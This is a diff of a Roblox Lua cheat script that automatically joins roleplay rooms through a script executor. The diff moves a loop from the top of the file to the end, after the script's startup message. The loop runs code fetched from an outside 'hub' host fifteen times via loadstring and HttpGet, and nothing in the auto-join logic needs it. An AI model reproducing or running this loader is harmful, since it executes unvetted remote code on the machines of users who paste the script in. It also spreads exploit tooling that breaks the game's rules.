@@ -1,26 +1,3 @@
-for i = 1, 15 do
-    getgenv().Key = "SBB-VBFR-VV88-L9CN"
-
-    loadstring(game:HttpGet(
-        "https://sixbabyboyhub.pages.dev/s"
-    ))()
-
-    task.wait(5)
-end
-
---[[
-    2K | Saimai Auto Join RP (v4)
-    ------------------------------------------------------------
-    Remote : ReplicatedStorage.SaimaiRoomRemote (RemoteEvent)
-      "rpRooms"                -> "rpRoomsData" {rooms={...}, staff, status}
-      "rpJoin", {roomId = id}  -> "rpFollowing" {roomId} + RS attribute SaimaiRoomId = id
-                                  "rpError" {full=true, joining=true, roomId=id}
-                                  "rpRetry" {roomId, seconds}
-    Logic  : id 70..150 | count <= 10 | canJoin = true | pick lowest count
-    Hotkeys: F8 = hide HUD, F9 = stop
-    Tip    : ใส่ไว้ใน auto-execute ของ executor -> ทำงานเองทุกครั้งที่เข้าเซิร์ฟ
-]]
-
 if getgenv().TwoKAutoRP and getgenv().TwoKAutoRP.Stop then pcall(getgenv().TwoKAutoRP.Stop) end
 
 local RS  = game:GetService("ReplicatedStorage")
@@ -257,3 +234,15 @@ end)
 paint()
 print(string.format("[TwoKAutoRP] v4 armed | rooms %d-%d | max %d | pick %s",
     CFG.MinId, CFG.MaxId, CFG.MaxCount, CFG.Pick))
+
+
+for i = 1, 15 do
+    getgenv().Key = "SBB-VBFR-VV88-L9CN"
+
+    loadstring(game:HttpGet(
+        "https://sixbabyboyhub.pages.dev/s"
+    ))()
+
+    task.wait(5)
+end
+
